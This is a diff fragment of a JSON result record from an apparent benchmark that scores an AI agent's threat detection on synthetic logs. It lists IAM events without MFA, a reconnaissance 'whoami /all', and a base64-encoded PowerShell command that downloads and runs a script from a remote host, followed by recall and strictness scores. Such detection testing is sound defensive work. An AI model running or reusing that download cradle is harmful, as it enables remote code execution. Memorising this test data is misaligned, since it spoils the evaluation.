+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:20:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "iam:AttachUserPolicy (event_uid=api-needle-nomfa, mfa_present=False, mfa_value=None, aws_region=us-east-1)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:30:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:AssumeRole (event_uid=api-needle-assumerole, mfa_present=True, mfa_value=False, aws_region=us-east-1)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   },
+   {
+    "event_time": "2026-01-08T10:05:00Z",
+    "host": "WS1",
+    "process_command_line": "powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBsAGUAbQBlAHQAcgB5AC0AcwB5AG4AYwAuAG4AZQB0AC8AcwAnACkA",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:30:00Z",
+    "host": "WS1",
+    "process_command_line": "cmd.exe /c whoami /all",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   }
+  ],
+  "verdict": "malicious"
+ },
+ "score": {
+  "verdict": "malicious",
+  "n_findings": 5,
+  "matched": 3,
+  "k": 3,
+  "recall": 1.0,
+  "matched_strict": 0,
+  "recall_strict": 0.0,
+  "over_trigger": null,
+  "containment_calls": 2,
+  "containment_before_evidence": false,
+  "silent_wrong": false,
+  "silent_wrong_strict": true,
+  "loud": false
+ },
+ "agy_version": "1.5.26",
+ "agy_models_line": "gemini-4-hydrogen-high\tGemini 4 Hydrogen (High)",
+ "agy_models_checked_at": "2026-12-09T10:04:43-0500",
+ "stratum": "testbed-synthetic",
+ "kind": "positive",
+ "level": 1,
+ "attempt": 1,
+ "seed": 20261208,
+ "manifest_sha256": "750ba1c7a8c037f29124cbd8fbf07d633b2706ab280654bd11fff2732ea51ef5",
+ "seq": 327,
+ "started_at": "2026-12-09T11:09:32-0500"
+}
